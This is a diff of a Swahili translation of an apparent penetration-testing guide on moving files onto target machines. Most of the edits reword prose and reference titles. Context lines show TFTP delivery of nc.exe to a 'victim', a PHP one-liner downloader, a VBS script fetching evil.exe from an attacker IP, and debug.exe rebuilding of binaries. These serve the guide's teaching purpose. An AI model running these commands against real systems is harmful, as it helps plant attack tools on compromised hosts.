@@ -572,7 +584,7 @@ goshs -dns -dns-ip 10.10.10.10 -smtp -smtp-domain [REDACTED]
 
 ## TFTP
 
-Kwa chaguo-msingi katika XP na 2003 (katika matoleo mengine, lazima iongezwe waziwazi wakati wa usakinishaji)
+Kwa chaguomsingi katika XP na 2003 (katika mifumo mingine inahitaji kuongezwa waziwazi wakati wa usakinishaji)
 
 Katika Kali, **washa seva ya TFTP**:
 
@@ -583,14 +595,14 @@ atftpd --daemon --port 69 /tftp
 cp /path/tp/nc.exe /tftp
 ```
 
-**Seva ya TFTP katika Python:**
+**Seva ya TFTP katika python:**
 
 ```bash
 pip install ptftpd
 ptftpd -p 69 tap0 . # ptftp -p <PORT> <IFACE> <FOLDER>
 ```
 
-Kwenye **mwathiriwa**, unganisha kwenye seva ya Kali:
+Katika **mashine lengwa**, unganisha kwenye seva ya Kali:
 
 ```bash
 tftp -i <KALI-IP> get nc.exe
@@ -598,7 +610,7 @@ tftp -i <KALI-IP> get nc.exe
 
 ## PHP
 
-Pakua faili kwa amri ya PHP ya mstari mmoja:
+Pakua faili ukitumia mstari mmoja wa PHP:
 
 ```bash
 echo "<?php file_put_contents('nameOfFile', fopen('http://192.168.1.102/file', 'r')); ?>" > down2.php
@@ -646,7 +658,7 @@ cscript wget.vbs http://10.11.0.5/evil.exe evil.exe
 
 ## Debug.exe
 
-Programu ya `debug.exe` hairuhusu tu kukagua faili za binary bali pia ina **uwezo wa kuziunda upya kutoka hex**. Hii inamaanisha kuwa kwa kutoa hex ya faili ya binary, `debug.exe` inaweza kutengeneza faili ya binary. Hata hivyo, ni muhimu kutambua kuwa debug.exe ina **kikomo cha kuunda faili zenye ukubwa wa hadi KB 64**.<sup>[[1]](#references)</sup>
+Programu ya `debug.exe` hairuhusu tu ukaguzi wa faili jozi, bali pia ina **uwezo wa kuzijenga upya kutoka kwenye hex**. Hii inamaanisha kwamba kwa kutoa hex ya faili jozi, `debug.exe` inaweza kutengeneza faili hilo la jozi. Hata hivyo, ni muhimu kutambua kwamba debug.exe ina **kikomo cha kuunganisha faili zenye ukubwa wa hadi kb 64**.<sup>[[1]](#references)</sup>
 
 ```bash
 # Reduce the size
@@ -654,24 +666,25 @@ upx -9 nc.exe
 wine exe2bat.exe nc.exe nc.txt
 ```
 
-Kisha nakili na ubandike maandishi hayo kwenye windows-shell, na faili linaloitwa nc.exe litaundwa.
+Kisha nakili na ubandike maandishi kwenye shell ya windows, na faili linaloitwa nc.exe litaundwa.
 
 ## <span class="translation-source-anchor" id="references"></span>Marejeleo
 
 - [1] [Kuhamisha faili kwenda Windows](https://chryzsh.gitbooks.io/pentestbook/content/transfering_files_to_windows.html)
-- [2] [Google Public DNS - DNS-over-HTTPS (DoH)](https://developers.google.com/speed/public-dns/docs/doh)
-- [3] [Rclone `crypt` backend](https://rclone.org/crypt/)
+- [2] [DNS ya Umma ya Google - DNS kupitia HTTPS (DoH)](https://developers.google.com/speed/public-dns/docs/doh)
+- [3] [Rclone `crypt` sehemu ya nyuma](https://rclone.org/crypt/)
 - [4] [goshs](https://github.com/patrickhener/goshs)
-- [5] [Discord kama C2 na ushahidi uliobaki kwenye cache](https://www.pentestpartners.com/security-blog/discord-as-a-c2-and-the-cached-evidence-left-behind/)
+- [5] [Discord kama C2 na ushahidi uliohifadhiwa kwenye akiba](https://www.pentestpartners.com/security-blog/discord-as-a-c2-and-the-cached-evidence-left-behind/)
 - [6] [Discord Webhooks – Tekeleza Webhook](https://discord.com/developers/docs/resources/webhook#execute-webhook)
-- [7] [Discord Forensic Suite (kichanganuzi cha cache)](https://github.com/jwdfir/discord_cache_parser)
-- [8] [Kupakia vitu kwa kutumia URL zilizosainiwa mapema - Amazon S3](https://docs.aws.amazon.com/AmazonS3/latest/userguide/PresignedUrlUploadObject.html)
-- [9] [QUIC-Exfil: Kutumia vibaya kipengele cha anwani inayopendelewa na seva cha QUIC kufanya mashambulizi ya kutoa data kwa siri](https://arxiv.org/abs/2505.05292)
-- [10] [Put Blob (REST API) - Azure Storage](https://learn.microsoft.com/en-us/rest/api/storageservices/put-blob)
-- [11] [Nyaraka za Rclone](https://rclone.org/docs/#configuration-encryption)
-- [12] [RubyHack – uchunguzi wa RubyGems na RubyDoc](https://www.rubyhack.ai/)
-- [13] [JFrog Security Research – uchambuzi wa GemStuffer](https://research.jfrog.com/post/gemstuffer-openai-rubygems)
-- [14] [RubyGems.org API – mbinu za gem na webhook](https://guides.rubygems.org/rubygems-org-api/)
-- [15] [Bitdefender – 3AM Yalenga Shule za Ulaya](https://www.bitdefender.com/en-us/blog/businessinsights/3am-ransomware-hybrid-ai-attack)
-
-{{#include ../banners/hacktricks-training.md}}
+- [7] [Kitengo cha Zana za Uchunguzi wa Kiforensiki cha Discord (kichanganuzi cha akiba)](https://github.com/jwdfir/discord_cache_parser)
+- [8] [Kupakia vipengee kwa kutumia URL zilizotiwa saini mapema - Amazon S3](https://docs.aws.amazon.com/AmazonS3/latest/userguide/PresignedUrlUploadObject.html)
+- [9] [QUIC-Exfil: Kutumia kipengele cha Anwani Inayopendelewa na Seva cha QUIC kutekeleza mashambulizi ya kutoa data nje](https://arxiv.org/abs/2505.05292)
+- [10] [Weka Blob (REST API) - Azure Storage](https://learn.microsoft.com/en-us/rest/api/storageservices/put-blob)
+- [11] [Hati za Rclone](https://rclone.org/docs/#configuration-encryption)
+- [12] [RubyHack – Uchunguzi wa RubyGems na RubyDoc](https://www.rubyhack.ai/)
+- [13] [Utafiti wa Usalama wa JFrog – Uchambuzi wa GemStuffer](https://research.jfrog.com/post/gemstuffer-openai-rubygems)
+- [14] [API ya RubyGems.org – mbinu za gem na webhook](https://guides.rubygems.org/rubygems-org-api/)
+- [15] [Bitdefender – 3AM Yashambulia Shule za Ulaya](https://www.bitdefender.com/en-us/blog/businessinsights/3am-ransomware-hybrid-ai-attack)
+- [16] [Virus Bulletin - Gorbag: Orcs kwenye mpaka (ripoti ya kiufundi)](https://virusbulletin.com/uploads/pdf/conference/vb2026/papers/Gorbag-Orcs-at-the-border.pdf)
+- [17] [Utafiti wa ESET - Gorbag: Orcs kwenye mpaka wakikusanya taarifa za kijasusi kutoka Ukrainia](https://welivesecurity.com/en/eset-research/gorbag-orcs-border-harvesting-intelligence-ukraine)
+- [18] [API ya Telegram Bot - tumaHati](https://core.telegram.org/bots/api#senddocument)
